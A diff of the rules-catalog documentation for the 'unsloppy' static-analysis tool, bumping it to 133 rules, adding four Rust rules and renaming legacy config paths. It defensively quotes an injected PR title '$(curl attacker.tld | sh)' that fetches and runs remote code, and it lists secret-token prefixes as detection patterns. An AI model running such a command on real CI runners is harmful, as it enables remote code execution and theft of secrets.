@@ -1,66 +1,45 @@
 ---
-title: "Rules Catalog (129 Native Rules)"
-description: "Exhaustive reference for all 129 native deterministic D0 rules (CORE_*, UI_*, 62 RUST_* including BeautifulRust, GO_*, TS_*, WIRE_*), Twelve-Factor checks, companion rules, custom rules, scoped exceptions, and human-only waivers."
+title: "Rules Catalog (133 Native Rules)"
+description: "Complete reference for all 133 native deterministic D0 rules (18 CORE_*, 16 UI_*, 66 RUST_* including 12 BeautifulRust rules, 18 GO_*, 11 TS_*, 4 WIRE_*), Twelve-Factor checks, companion rules, custom rules, scoped exceptions, and human-only waivers."
+keywords:
+  - rules catalog
+  - RUST_PROD_UNWRAP
+  - BeautifulRust
+  - CORE_12F
+  - UI_WCAG_LOW_CONTRAST
 ---
 
-<Badge color="orange">v0.9.0</Badge> <Badge color="green">129 Native D0 Rules</Badge> <Badge color="purple">18 CORE · 16 UI / WCAG</Badge> <Badge color="blue">62 RUST</Badge> <Badge color="teal">18 GO · 11 TS · 4 WIRE</Badge>
+<Badge color="blue">v0.9.0</Badge>{" "}
+<Badge color="green">133 Native D0 Rules</Badge>{" "}
+<Badge color="purple">18 CORE · 16 UI / WCAG</Badge>{" "}
+<Badge color="teal">66 RUST · 18 GO · 11 TS · 4 WIRE</Badge>
 
 <Columns cols={2}>
 
-<Card title="New in v0.9.0: 8 BeautifulRust AST & Rustdoc Rules" icon="code" color="#0284C7">
-  Expands `RUST_*` from 54 to 62 with AST and doc checks not covered by default Clippy: `RUST_DERIVABLE_STRUCT_BOUNDS`, `RUST_CUSTOM_ORD_DERIVED_EQ`, `RUST_PUBLIC_MISSING_DEBUG`, `RUST_ERROR_ENUM_NO_ERROR_IMPL`, `RUST_DOC_EXAMPLE_UNWRAP`, `RUST_PUB_STD_INTO_IMPL`, `RUST_AD_HOC_FROM_STR`, and `RUST_DROP_BLOCKING`.
+<Card title="12 BeautifulRust AST & Rustdoc Rules" icon="code">
+  Expands `RUST_*` to 66 with AST and rustdoc checks not covered by default Clippy: `RUST_DERIVABLE_STRUCT_BOUNDS`, `RUST_CUSTOM_ORD_DERIVED_EQ`, `RUST_PUBLIC_MISSING_DEBUG`, `RUST_ERROR_ENUM_NO_ERROR_IMPL`, `RUST_DOC_EXAMPLE_UNWRAP`, `RUST_PUB_STD_INTO_IMPL`, `RUST_AD_HOC_FROM_STR`, `RUST_DROP_BLOCKING`, `RUST_SENSITIVE_FIELD_DEBUG`, `RUST_ENV_MUTATION_IN_PROD`, `RUST_PUB_REF_OPTION_PARAM`, and `RUST_MISMATCHED_SMART_PTR`.
 </Card>
 
-<Card title="New in v0.9.0: Scoped Exceptions & File-Level Waivers" icon="shield-halved" color="#C2410C">
+<Card title="Scoped Exceptions & File-Level Waivers" icon="shield-halved">
   Exempt native or companion (`DESLOPFY_*`, `DESLOP_PLEASE_*`, `ANTISLOP_*`) rules by path glob in `unsloppy.toml` `[[exceptions]]`, `.unsloppy/waivers.json`, or `// unsloppy:allow-file` with strict 12+ char reason, expiry, and stale validation.
 </Card>
 
 </Columns>
 
-`unsloppy check` executes **129 deterministic `D0` static rules** across `CORE_*` (18), `UI_*` (16), `RUST_*` (62), `GO_*` (18), `TS_*` (11), and `WIRE_*` (4) in under 500 ms without invoking a compiler or an LLM. When installed in your workspace, it also ingests structured findings from `deslop-please` (`v0.3.0+`), `cargo-deslopfy` (`v0.5.0+`), `anti-slop` (`v4.1+`), `tokensave`, and Rust ecosystem/deep tools (`cargo-audit`, `cargo-vet`, `cargo-hakari`, `cargo-geiger`, `cargo-anneal`, `cargo-llvm-cov`, `cargo-mutants`, `cargo-careful`, `rust-anything`, `fast-anything`).
+`unsloppy check` executes **133 deterministic `D0` static rules** across `CORE_*` (18), `UI_*` (16), `RUST_*` (66), `GO_*` (18), `TS_*` (11), and `WIRE_*` (4) in under 500 ms without invoking a compiler or an LLM. When installed in your workspace, it also ingests Turso-cached findings from `deslop-please` (`v0.3.0+`), `cargo-deslopfy` (`v0.5.0+`), `anti-slop` (`v4.1+`), `tokensave`, and Rust ecosystem tools (`cargo-audit`, `cargo-outdated`, `cargo-vet`, `cargo-hakari`, `cargo-geiger`, `cargo-anneal`, `cargo-llvm-cov`, `cargo-mutants`, `cargo-careful`, `rust-anything`, `fast-anything`).
 
-Every finding reports **What failed**, **Why it matters**, and **Exact Fix instructions**, and can be inspected interactively from the CLI or MCP:
+Every finding reports **What failed**, **Why it matters**, and **Exact Fix instructions**, and can be inspected from the CLI or MCP:
 
 ```bash
-unsloppy rules                         # list all 129 native D0 rules
+unsloppy rules                         # list all 133 native D0 rules
 unsloppy rules --lang rust             # filter by rust, go, typescript (ts), wire, or agnostic
 unsloppy rules --query timeout         # search IDs, summaries, rationales, and fixes
 unsloppy rules show RUST_PROD_UNWRAP   # print full summary, why, and fix for one rule
 ```
 
----
-
-## Table of Contents
-
-1. [Architecture & Detection Semantics](#1-architecture--detection-semantics)
-2. [All 129 Native D0 Rules](#2-all-129-native-d0-rules)
-   - [2.1 `CORE_*` & `UI_*` Rules: Language-Agnostic, GitHub Actions, Twelve-Factor & Native UI/WCAG (34)](#21-core_--ui_-rules-language-agnostic-github-actions-twelve-factor--native-uiwcag-34)
-   - [2.2 `RUST_*` Rules: Rust, Cargo, BeautifulRust & API Guidelines (62)](#22-rust_-rules-rust-cargo-beautifulrust--api-guidelines-62)
-     - [2.2.1 Panic & Crash Safety (4)](#221-panic--crash-safety-4)
-     - [2.2.2 Async & Concurrency (4)](#222-async--concurrency-4)
-     - [2.2.3 Security, I/O & Resource Bounds (7)](#223-security-io--resource-bounds-7)
-     - [2.2.4 Unsafe & Soundness (6)](#224-unsafe--soundness-6)
-     - [2.2.5 Rust Idioms, BeautifulRust & API Guidelines R1-R50 (22)](#225-rust-idioms-beautifulrust--api-guidelines-r1-r50-22)
-     - [2.2.6 Error Handling & Lint Hygiene (9)](#226-error-handling--lint-hygiene-9)
-     - [2.2.7 Architecture, Cargo Manifests & Test Hygiene (10)](#227-architecture-cargo-manifests--test-hygiene-10)
-   - [2.3 `GO_*` — Go Safety, Concurrency, UI & Architecture Rules (18)](#23-go_--go-safety-concurrency-ui--architecture-rules-18)
-     - [2.3.1 Error & Panic Safety (5)](#231-error--panic-safety-5)
-     - [2.3.2 Concurrency, Timers & Reactive UI Thread Safety (6)](#232-concurrency-timers--reactive-ui-thread-safety-6)
-     - [2.3.3 HTTP, SQL & Subprocess Safety (6)](#233-http-sql--subprocess-safety-6)
-     - [2.3.4 Package Architecture (1)](#234-package-architecture-1)
-   - [2.4 `TS_*` — TypeScript Safety, Async & Architecture Rules (11)](#24-ts_--typescript-safety-async--architecture-rules-11)
-     - [2.4.1 Type Safety, Suppressions & Secrets (4)](#241-type-safety-suppressions--secrets-4)
-     - [2.4.2 Async, Error Handling & Runtime Pitfalls (6)](#242-async-error-handling--runtime-pitfalls-6)
-     - [2.4.3 Module Layer Architecture (1)](#243-module-layer-architecture-1)
-   - [2.5 `WIRE_*` — Cross-Language Backend/Frontend Contract Rules (4)](#25-wire_--cross-language-backendfrontend-contract-rules-4)
-3. [Complete Companion Rule Reference](#3-complete-companion-rule-reference)
-   - [3.1 `DESLOP_PLEASE_*` (`deslop-please` v0.3.0+)](#31-deslop_please_-deslop-please-v030)
-   - [3.2 `DESLOPFY_*` (`cargo-deslopfy` v0.5.0+)](#32-deslopfy_-cargo-deslopfy-v050)
-   - [3.3 `ANTISLOP_*` (`anti-slop` v4.1+)](#33-antislop_-anti-slop-v41)
-   - [3.4 `TOKENSAVE_*` (`tokensave`)](#34-tokensave_-tokensave)
-   - [3.5 Rust Ecosystem & Deep Companions (`CARGO_*`, `RUST_ANYTHING_*`, `FAST_ANYTHING_*`)](#35-rust-ecosystem--deep-companions-cargo_-rust_anything_-fast_anything_)
-4. [Custom Rules Cookbook (`[[custom_rules]]`)](#4-custom-rules-cookbook-custom_rules)
-5. [Disabling Rules, Scoped Exceptions, Inline Suppressions & Human-Only Waivers](#5-disabling-rules-scoped-exceptions-inline-suppressions--human-only-waivers)
+<Prompt description="Fix findings cleanly without adding waivers or exceptions" actions={["copy", "cursor"]}>
+Run `unsloppy check --changed --strict --format agent --verbose`. Fix every P0 and P1 root cause directly in code without adding `[[exceptions]]`, waivers, or bare `#[allow(...)]`. Use `unsloppy plan --script python` for mechanical multi-file batches, then re-verify to 100/100.
+</Prompt>
 
 ---
 
@@ -84,7 +63,7 @@ Every language pack parses source files into a real AST first for structural pre
 
 ### 1.2 File Discovery, Directory Exclusions & Test-Region Exclusion
 
-File discovery (`crates/scan/src/walker.rs`) walks the workspace in parallel via `ignore::WalkBuilder`, skipping symlinks, `.gitignore`/`.git/info/exclude` entries, and default build/state directories (`.git`, `target`, `node_modules`, `dist`, `build`, `vendor`, `.unsloppy`, `.deslop`, `.ohmyrust`, `.tokensave`), plus any `exclude_dirs` configured in `unsloppy.toml` / `deslop.toml`. Source reads are bounded (`16 MiB` for language files, `2 MiB` for agnostic configs).
+File discovery (`crates/scan/src/walker.rs`) walks the workspace in parallel via `ignore::WalkBuilder`, skipping symlinks, `.gitignore`/`.git/info/exclude` entries, and default build/state directories (`.git`, `target`, `node_modules`, `dist`, `build`, `vendor`, `.unsloppy`, `.ohmyrust`, `.tokensave`), plus any `exclude_dirs` configured in `unsloppy.toml`. Source reads are bounded (`16 MiB` for language files, `2 MiB` for agnostic configs).
 
 Each file is classified into a `FileScope` (`classify_scope`):
 
@@ -100,7 +79,7 @@ Each file is classified into a `FileScope` (`classify_scope`):
 - AST `RegionVisitor` marks every line inside `#[test]`, `#[*::test]` (such as `#[tokio::test]`), `#[cfg(test)]`, `#[cfg(all(test, ...))]`, and `#[cfg(any(..., test))]` as `in_test = true`, while explicitly **keeping `#[cfg(not(test))]` as production code**.
 - Out-of-line test modules (`#[cfg(test)] mod foo;` resolved via `collect_cfg_test_module_paths`) are also marked as test files.
 - Inside `cfg_if!` blocks, outer branch `#[cfg(...)]` attributes are propagated onto each contained item before `has_test_attr` runs.
-- In lexical fallback mode, `strip.rs` and `core-scanner/src/rules/mod.rs` track `#[cfg(test)]` / `#[cfg(all(test` brace depth to skip test blocks.
+- In lexical fallback mode, `strip.rs` and `unsloppy-scan/src/rules/mod.rs` track `#[cfg(test)]` / `#[cfg(all(test` brace depth to skip test blocks.
 
 ### 1.3 `impl Drop` Detection
 
@@ -111,7 +90,7 @@ In `crates/lang-rust/src/ast/regions.rs`, `RegionVisitor::visit_item_impl` inspe
 `unsloppy` enriches every finding with deterministic triage metadata (`crates/report/src/batch_hints.rs` and `crates/report/src/organize/classify.rs`):
 
 - **Priority Tiers (`P0`–`P3`, `finding_priority`)**:
-  - **`P0` (Highest urgency)**: Security, unsafety, injection, secrets, expired waivers, or `RuntimeD2` findings — any rule ID starting with `SEC_` or containing `UNSAFE`, `INJECTION`, `SECRET`, `EXPIRED_WAIVER`, or `layer == Layer::RuntimeD2`.
+  - **`P0` (Highest urgency)**: Security, unsafety, injection, secrets, expired waivers, or `RuntimeD2` findings: any rule ID starting with `SEC_` or containing `UNSAFE`, `INJECTION`, `SECRET`, `EXPIRED_WAIVER`, or `layer == Layer::RuntimeD2`.
   - **`P1`**: Blocking `Severity::Error` findings not already in `P0`.
   - **`P2`**: Architectural and maintainability `Severity::Warning` findings (rule IDs containing `TOO_LONG`, `LONG_FILE`, `CYCLE`, `TANGLE`, `FIELD_LEAK`, `WIDE_DIRECTORY`, `SHALLOW`, `TIME_IN_TEST`, `LAYER`, `CLONE`, `DEAD`, or `DUP`).
   - **`P3`**: Hygiene and cleanup `Severity::Warning` findings.
@@ -121,15 +100,18 @@ In `crates/lang-rust/src/ast/regions.rs`, `RegionVisitor::visit_item_impl` inspe
   - **`low` (flagged as `possible_false_positive = true`, rendered with `~` in human output)**:
     1. Findings whose message contains `[unmatched rename/move]` (diff rename artifact).
     2. `FAN_IN` warnings on shared core/utility paths (`core-`, `/util`, `/common`, `/shared`, `config.rs`, `exec.rs`, `fs.rs`, `types.rs`).
-    3. `Severity::Warning` findings inside non-production paths (`/tests/`, `tests/`, `/fixtures/`, `/testdata/`, `/examples/`, `/mocks/`, `.gen.`, `_generated`, `*_test.rs`, `*_test.go`, `*.test.ts`, `*.spec.ts`) — **except** `*TIME_IN_TEST`, which specifically targets tests.
+    3. `Severity::Warning` findings inside non-production paths (`/tests/`, `tests/`, `/fixtures/`, `/testdata/`, `/examples/`, `/mocks/`, `.gen.`, `_generated`, `*_test.rs`, `*_test.go`, `*.test.ts`, `*.spec.ts`): **except** `*TIME_IN_TEST`, which specifically targets tests.
 
 ---
 
-## 2. All 129 Native D0 Rules
+## 2. All 133 Native D0 Rules
 
-> **Note on configuration & state filenames**: `unsloppy` reads `unsloppy.toml` (falling back to legacy `deslop.toml`) and `.unsloppy/waivers.json` (falling back to legacy `.deslop/waivers.json`). Rule summaries, rationales, and fixes below match the canonical rule catalog verbatim.
+<Note>
+Rule summaries, rationales, and fixes below match the canonical Rust rule catalog verbatim (`unsloppy rules`). Select a pack tab below to browse by language.
+</Note>
 
----
+<Tabs>
+<Tab title="CORE_* & UI_* (34)" icon="shield-check">
 
 ### 2.1 `CORE_*` & `UI_*` Rules: Language-Agnostic, GitHub Actions, Twelve-Factor & Native UI/WCAG (34)
 
@@ -169,19 +151,19 @@ Enforced across all scannable source files, manifests, waivers, workspace crate 
 - **Severity:** `error` · **Language:** `agnostic` · **Layer:** `D0-static`
 - **Summary:** Workspace crate dependency violates layer ordering or introduces a dependency cycle.
 - **Why it matters:** Upward or cyclic crate edges break modular architecture and cause unnecessary rebuild cascades.
-- **How to fix:** Move shared contracts into a lower-layer crate matching `layer_order` in `deslop.toml` so dependencies only point downward without cycles.
+- **How to fix:** Move shared contracts into a lower-layer crate matching `layer_order` in `unsloppy.toml` so dependencies only point downward without cycles.
 
 #### `CORE_EXPIRED_WAIVER`
 - **Severity:** `error` · **Language:** `agnostic` · **Layer:** `D0-static`
 - **Summary:** Project waiver has passed its `expires_on` deadline.
 - **Why it matters:** Expired exceptions allow temporary debt to silently stay permanently unfixed.
-- **How to fix:** Resolve the underlying finding and delete the waiver entry from `.deslop/waivers.json`.
+- **How to fix:** Resolve the underlying finding and delete the waiver entry from `.unsloppy/waivers.json`.
 
 #### `CORE_STALE_WAIVER`
 - **Severity:** `warning` · **Language:** `agnostic` · **Layer:** `D0-static`
 - **Summary:** Project waiver matches zero findings or references a missing file.
 - **Why it matters:** Dead waiver entries clutter verification receipts and risk masking future bugs at the same file path.
-- **How to fix:** Remove unused entries from `.deslop/waivers.json`.
+- **How to fix:** Remove unused entries from `.unsloppy/waivers.json`.
 
 #### `CORE_GHA_TEMPLATE_INJECTION`
 - **Severity:** `error` · **Language:** `agnostic` · **Layer:** `D0-static`
@@ -245,7 +227,11 @@ Enforced across all scannable source files, manifests, waivers, workspace crate 
 
 #### Native UI, Accessibility & Copy Rules (`UI_*`, 16 Rules)
 
-Backed natively by `cssparser`, `csscolorparser`, and `scraper` with zero browser or JS runtime dependency:
+Backed natively by `cssparser`, `csscolorparser`, and `scraper` with zero browser or JS runtime dependency. `UI_WCAG_LOW_CONTRAST` evaluates WCAG 2.x relative luminance contrast directly in Rust:
+
+$$
+\text{Contrast Ratio} = \frac{L_1 + 0.05}{L_2 + 0.05} \ge 4.5 \quad (\text{or } 3.0 \text{ for } 18\text{px+ large text})
+$$
 
 - **`UI_WCAG_LOW_CONTRAST`** (`warning`): Paired foreground/background colors fail WCAG 2.x AA contrast (below 4.5:1; 3.0:1 for 18px+ large text).
 - **`UI_OUTLINE_NONE_NO_FOCUS`** (`warning`): Stylesheet removes focus outlines (`outline: none` / `outline: 0`) without a `:focus-visible` replacement meeting 3:1 contrast.
@@ -266,7 +252,7 @@ Backed natively by `cssparser`, `csscolorparser`, and `scraper` with zero browse
 
 #### Examples (`CORE_*`)
 
-**`CORE_HARDCODED_SECRET`** — Never commit literals matching token prefixes (`AKIA`, `ghp_`, `github_pat_`, `sk-proj-`, `sk-ant-`, `xoxb-`, `xoxp-`) or PEM private keys:
+**`CORE_HARDCODED_SECRET`**: Never commit literals matching token prefixes (`AKIA`, `ghp_`, `github_pat_`, `sk-proj-`, `sk-ant-`, `xoxb-`, `xoxp-`) or PEM private keys:
 
 ```rust
 // Bad: literal token committed to source
@@ -278,17 +264,17 @@ fn github_token() -> Result<String, ConfigError> {
 }
 ```
 
-**`CORE_NON_ATOMIC_SECRET_WRITE`** — Never truncate-write secrets or `waivers.json` directly:
+**`CORE_NON_ATOMIC_SECRET_WRITE`**: Never truncate-write secrets or `waivers.json` directly:
 
 ```rust
 // Bad: crash mid-write leaves truncated credential file
 std::fs::write("token.json", payload)?;
 
 // Good: write to sibling temp file, fsync, and atomically rename
-core_io::atomic_write(Path::new("token.json"), payload.as_bytes())?;
+unsloppy_sys::atomic_write(Path::new("token.json"), payload.as_bytes())?;
 ```
 
-**`CORE_GHA_TEMPLATE_INJECTION`** — Never interpolate `${{ github.event.* }}` directly inside `run:`:
+**`CORE_GHA_TEMPLATE_INJECTION`**: Never interpolate `${{ github.event.* }}` directly inside `run:`:
 
 ```yaml
 # Bad: PR title like `$(curl attacker.tld | sh)` executes in the runner shell
@@ -302,7 +288,7 @@ core_io::atomic_write(Path::new("token.json"), payload.as_bytes())?;
   run: printf 'Title: %s\n' "$PR_TITLE"
 ```
 
-**`CORE_BOUNDARY_DAG`** — Dependencies in `unsloppy.toml` / `deslop.toml` (`layer_order` / `crate_order`) must point strictly downward:
+**`CORE_BOUNDARY_DAG`**: Dependencies in `unsloppy.toml` (`layer_order` / `crate_order`) must point strictly downward:
 
 ```toml
 # unsloppy.toml
@@ -312,9 +298,10 @@ layer_order = ["core", "pack", "mcp", "cli"]
 # Good: move shared types into `schema` so `lang-rust` and `scan` both depend downward
 ```
 
----
+</Tab>
+<Tab title="RUST_* (66)" icon="gear">
 
-### 2.2 `RUST_*` Rules: Rust, Cargo, BeautifulRust & API Guidelines (62)
+### 2.2 `RUST_*` Rules: Rust, Cargo, BeautifulRust & API Guidelines (66)
 
 #### 2.2.1 Panic & Crash Safety (4)
 
@@ -344,7 +331,7 @@ layer_order = ["core", "pack", "mcp", "cli"]
 
 ###### Examples (Panic & Crash Safety)
 
-**`RUST_PROD_UNWRAP`** — Propagate or handle `Option`/`Result` instead of panicking:
+**`RUST_PROD_UNWRAP`**: Propagate or handle `Option`/`Result` instead of panicking:
 
 ```rust
 // Bad: crashes process if header or env var is absent
@@ -362,7 +349,7 @@ fn parse_limit(raw: Option<&str>) -> Result<usize, LimitError> {
 }
 ```
 
-**`RUST_DROP_PANIC`** — Never panic during `Drop` unwinding:
+**`RUST_DROP_PANIC`**: Never panic during `Drop` unwinding:
 
 ```rust
 // Bad: double-panic aborts immediately if `flush()` fails during stack unwind
@@ -412,7 +399,7 @@ impl Drop for FileSink {
 
 ###### Examples (Async & Concurrency)
 
-**`RUST_MUTEX_ACROSS_AWAIT`** — Scope `std::sync::MutexGuard` strictly before any `.await`:
+**`RUST_MUTEX_ACROSS_AWAIT`**: Scope `std::sync::MutexGuard` strictly before any `.await`:
 
 ```rust
 // Bad: OS mutex guard stays alive across `.await`, risking executor deadlock
@@ -432,7 +419,7 @@ async fn update_cache(state: &std::sync::Mutex<Vec<String>>, url: &str) -> Resul
 }
 ```
 
-**`RUST_BLOCKING_IN_ASYNC`** — Offload blocking I/O or use async primitives (`spawn_blocking` closures are recognized by the AST visitor and do not false-positive):
+**`RUST_BLOCKING_IN_ASYNC`**: Offload blocking I/O or use async primitives (`spawn_blocking` closures are recognized by the AST visitor and do not false-positive):
 
 ```rust
 // Bad: blocks the Tokio worker thread on synchronous disk I/O
@@ -496,7 +483,7 @@ async fn load_cfg(path: PathBuf) -> std::io::Result<String> {
 
 ###### Examples (Security, I/O & Resource Bounds)
 
-**`RUST_UNREAD_PIPED_STDIO`** — Always drain child pipes or use `wait_with_output()`:
+**`RUST_UNREAD_PIPED_STDIO`**: Always drain child pipes or use `wait_with_output()`:
 
 ```rust
 // Bad: child deadlocks once stdout/stderr exceeds the ~64 KiB OS pipe buffer
@@ -507,7 +494,7 @@ let status = child.wait()?;
 let output = Command::new("git").arg("diff").output()?;
 ```
 
-**`RUST_SQLITE_DEFERRED_TX`** — Acquire the SQLite write lock up front so `busy_timeout` works under WAL contention:
+**`RUST_SQLITE_DEFERRED_TX`**: Acquire the SQLite write lock up front so `busy_timeout` works under WAL contention:
 
 ```rust
 // Bad: conn.transaction() defaults to DEFERRED; upgrade to write fails immediately with SQLITE_BUSY
@@ -517,7 +504,7 @@ let tx = conn.transaction()?;
 let tx = conn.transaction_with_behavior(TransactionBehavior::Immediate)?;
 ```
 
-**`RUST_UNBOUNDED_DEFLATE`** — Cap decompression against ZIP bombs:
+**`RUST_UNBOUNDED_DEFLATE`**: Cap decompression against ZIP bombs:
 
 ```rust
 // Bad: tiny compressed payload can expand to gigabytes in memory
@@ -572,7 +559,7 @@ DeflateDecoder::new(bytes).take(MAX_INFLATE_BYTES).read_to_end(&mut out)?;
 
 ###### Examples (Unsafe & Soundness)
 
-**`RUST_UNDOCUMENTED_UNSAFE` & `RUST_UNSAFE_FN_NO_SAFETY_DOC`** — Document caller preconditions in `/// # Safety` and local invariants in `// SAFETY:` (`>= 12` non-placeholder characters):
+**`RUST_UNDOCUMENTED_UNSAFE` & `RUST_UNSAFE_FN_NO_SAFETY_DOC`**: Document caller preconditions in `/// # Safety` and local invariants in `// SAFETY:` (`>= 12` non-placeholder characters):
 
 ```rust
 // Bad: neither rustdoc `# Safety` nor a concrete `// SAFETY:` invariant
@@ -727,6 +714,30 @@ pub unsafe fn read_byte(ptr: *const u8) -> u8 {
 - **Why it matters:** Blocking inside `Drop` stalls async executors, causes deadlocks during unwinding, and hides cleanup failures (BeautifulRust).
 - **How to fix:** Move blocking teardown into an explicit fallible `close()` / `shutdown()` method and keep `Drop` fast and non-blocking.
 
+##### `RUST_SENSITIVE_FIELD_DEBUG`
+- **Severity:** `warning` · **Language:** `rust` · **Layer:** `D0-static`
+- **Summary:** Struct deriving `Debug` contains a sensitive credential field (`password`, `secret`, `api_key`, `*_token`, `*_key`).
+- **Why it matters:** Derived `Debug` prints every field verbatim into logs, panic messages, and traces, leaking credentials (BeautifulRust / C-DEBUG).
+- **How to fix:** Implement a custom `fmt::Debug` that prints `"[REDACTED]"` for sensitive fields or wrap them in `secrecy::SecretString`.
+
+##### `RUST_ENV_MUTATION_IN_PROD`
+- **Severity:** `error` · **Language:** `rust` · **Layer:** `D0-static`
+- **Summary:** Production code mutates process-global environment variables via `std::env::set_var` or `remove_var`.
+- **Why it matters:** Mutating process environment variables while another thread calls `getenv` causes POSIX data races and undefined behavior (marked `unsafe` in Rust 2024).
+- **How to fix:** Pass configuration explicitly via parameters or structs, or set child process variables with `Command::env(k, v)`.
+
+##### `RUST_PUB_REF_OPTION_PARAM`
+- **Severity:** `warning` · **Language:** `rust` · **Layer:** `D0-static`
+- **Summary:** Public library function accepts `&Option<T>` instead of `Option<&T>`.
+- **Why it matters:** Requiring `&Option<T>` forces callers to materialize an owned `Option<T>` instead of passing `None` or borrowing an existing `&T` (BeautifulRust).
+- **How to fix:** Change `&Option<T>` to `Option<&T>` (or `Option<&str>` / `Option<&[T]>`) and have callers pass `opt.as_ref()` / `opt.as_deref()`.
+
+##### `RUST_MISMATCHED_SMART_PTR`
+- **Severity:** `warning` · **Language:** `rust` · **Layer:** `D0-static`
+- **Summary:** Combines incompatible thread-safety smart pointers (`Arc<RefCell<T>>`, `Arc<Cell<T>>`, `Rc<Mutex<T>>`, or `Rc<RwLock<T>>`).
+- **Why it matters:** `Arc<RefCell<T>>` pays atomic refcounting overhead while remaining `!Send`/`!Sync`, and `Rc<Mutex<T>>` pays OS lock overhead on a single-threaded handle (BeautifulRust).
+- **How to fix:** Pair thread-safe primitives (`Arc<Mutex<T>>`/`Arc<RwLock<T>>`) or single-thread primitives (`Rc<RefCell<T>>`/`Rc<Cell<T>>`).
+
 ###### Examples (Rust Idioms, BeautifulRust & API Guidelines)
 
 **`RUST_DERIVABLE_STRUCT_BOUNDS` & `RUST_CUSTOM_ORD_DERIVED_EQ`** (keep type bounds on `impl` blocks and keep `Ord`/`Eq`/`Hash` consistent):
@@ -767,7 +778,7 @@ impl Session {
 }
 ```
 
-**`RUST_RAW_BOOL_PARAM`** — Replace ambiguous boolean flags with a two-variant enum:
+**`RUST_RAW_BOOL_PARAM`**: Replace ambiguous boolean flags with a two-variant enum:
 
 ```rust
 // Bad: call site `apply_patch(true)` gives no hint what `true` means
@@ -778,7 +789,7 @@ pub enum ApplyMode { DryRun, Commit }
 pub fn apply_patch(mode: ApplyMode) -> Result<(), PatchError> { /* ... */ Ok(()) }
 ```
 
-**`RUST_PUBLIC_GET_PREFIX` & `RUST_PUB_REF_OWNED_PARAM`** — Idiomatic accessors and borrowed slice/path parameters:
+**`RUST_PUBLIC_GET_PREFIX` & `RUST_PUB_REF_OWNED_PARAM`**: Idiomatic accessors and borrowed slice/path parameters:
 
 ```rust
 // Bad: `get_` accessor prefix + `&PathBuf` forces callers to allocate a PathBuf
@@ -798,7 +809,7 @@ impl ServerConfig {
 pub fn load_manifest(path: &std::path::Path) -> Result<Manifest, LoadError> { /* ... */ }
 ```
 
-**`RUST_PUBLIC_STRING_ERROR`** — Return a structured `thiserror` error enum instead of `String`:
+**`RUST_PUBLIC_STRING_ERROR`**: Return a structured `thiserror` error enum instead of `String`:
 
 ```rust
 // Bad: callers cannot match variants and `Error::source()` is lost
@@ -882,7 +893,7 @@ pub fn parse_port(raw: &str) -> Result<u16, PortError> {
 
 ###### Examples (Error Handling & Lint Hygiene)
 
-**`RUST_LOSSY_MAP_ERR`** — Preserve the root cause rather than replacing it with `|_|`:
+**`RUST_LOSSY_MAP_ERR`**: Preserve the root cause rather than replacing it with `|_|`:
 
 ```rust
 // Bad: OS permission/ENOENT reason is thrown away
@@ -895,7 +906,7 @@ fs::read_to_string(path).map_err(|source| ConfigError::ReadFailed {
 })?;
 ```
 
-**`RUST_ALLOW_WITHOUT_REASON` / `RUST_ALLOW_OVER_EXPECT`** — Use `#[expect]` with a real reason (`>= 12` chars) so the compiler notifies you once the suppression is no longer needed:
+**`RUST_ALLOW_WITHOUT_REASON` / `RUST_ALLOW_OVER_EXPECT`**: Use `#[expect]` with a real reason (`>= 12` chars) so the compiler notifies you once the suppression is no longer needed:
 
 ```rust
 // Bad: silent forever and explains nothing
@@ -987,9 +998,10 @@ tokio = { version = "1", features = ["sync"] }
 proto = { git = "https://example.com/proto.git", rev = "8a1c9f4d2e" }
 ```
 
----
+</Tab>
+<Tab title="GO_* (18)" icon="terminal">
 
-### 2.3 `GO_*` — Go Safety, Concurrency, UI & Architecture Rules (18)
+### 2.3 `GO_*`: Go Safety, Concurrency, UI & Architecture Rules (18)
 
 #### 2.3.1 Error & Panic Safety (5)
 
@@ -1064,7 +1076,7 @@ func LoadConfig(path string) (err error) {
 ##### `GO_DEFER_IN_LOOP`
 - **Severity:** `warning` · **Language:** `go` · **Layer:** `D0-static`
 - **Summary:** `defer` statement runs inside a `for` loop body.
-- **Why it matters:** Go runs deferred calls when the enclosing function returns, not at each loop iteration—leaking file descriptors and mutex locks until loop exit.
+- **Why it matters:** Go runs deferred calls when the enclosing function returns, not at each loop iteration, leaking file descriptors and mutex locks until loop exit.
 - **How to fix:** Extract the loop iteration body into a helper function or close/unlock explicitly at the end of each iteration.
 
 ##### `GO_TIME_AFTER_IN_LOOP`
@@ -1251,9 +1263,10 @@ import "example.com/app/internal/infra"
 // Good: define interface in internal/domain and inject implementation from internal/infra
 ```
 
----
+</Tab>
+<Tab title="TS_* (11)" icon="window">
 
-### 2.4 `TS_*` — TypeScript Safety, Async & Architecture Rules (11)
+### 2.4 `TS_*`: TypeScript Safety, Async & Architecture Rules (11)
 
 #### 2.4.1 Type Safety, Suppressions & Secrets (4)
 
@@ -1366,14 +1379,14 @@ export function refreshInBackground(onError: (err: unknown) => void): void {
 
 ##### `TS_ARCH_BOUNDARY`
 - **Severity:** `error` · **Language:** `typescript` · **Layer:** `D0-static`
-- **Summary:** TypeScript module imports a higher layer defined in `ts_layer_order` of `deslop.toml`.
+- **Summary:** TypeScript module imports a higher layer defined in `ts_layer_order` of `unsloppy.toml`.
 - **Why it matters:** Upward imports across application layers introduce cycles and tangle core domain code with UI/framework shells.
 - **How to fix:** Invert the dependency with callbacks/interfaces in the lower layer, or move shared types into a lower layer listed earlier in `ts_layer_order`.
 
 ###### Example (`TS_ARCH_BOUNDARY`)
 
 ```toml
-# unsloppy.toml / deslop.toml
+# unsloppy.toml
 ts_layer_order = ["domain", "services", "ui"]
 ```
 
@@ -1385,17 +1398,18 @@ import { WidgetProps } from "../ui/Widget";
 import type { DomainItem } from "../domain/model";
 ```
 
----
+</Tab>
+<Tab title="WIRE_* (4)" icon="layers">
 
-### 2.5 `WIRE_*` — Cross-Language Backend/Frontend Contract Rules (4)
+### 2.5 `WIRE_*`: Cross-Language Backend/Frontend Contract Rules (4)
 
-Configure `wire_dto_types` and `wire_client_dirs` in `unsloppy.toml` / `deslop.toml` to enforce end-to-end backend/frontend parity:
+Configure `wire_dto_types` and `wire_client_dirs` in `unsloppy.toml` to enforce end-to-end backend/frontend parity:
 
 ##### `WIRE_EXHAUSTIVE_DESTRUCTURE`
 - **Severity:** `error` · **Language:** `cross-wire` · **Layer:** `D0-static`
 - **Summary:** Protocol data-transfer object (DTO) struct destructuring uses wildcard `..`, silently dropping fields across layers.
 - **Why it matters:** When a protocol message gains a field, `..` ignores it without a compiler error, causing mismatched defaults between producer and consumer.
-- **How to fix:** Destructure every field of DTO types listed in `wire_dto_types` in `deslop.toml` explicitly without `..`.
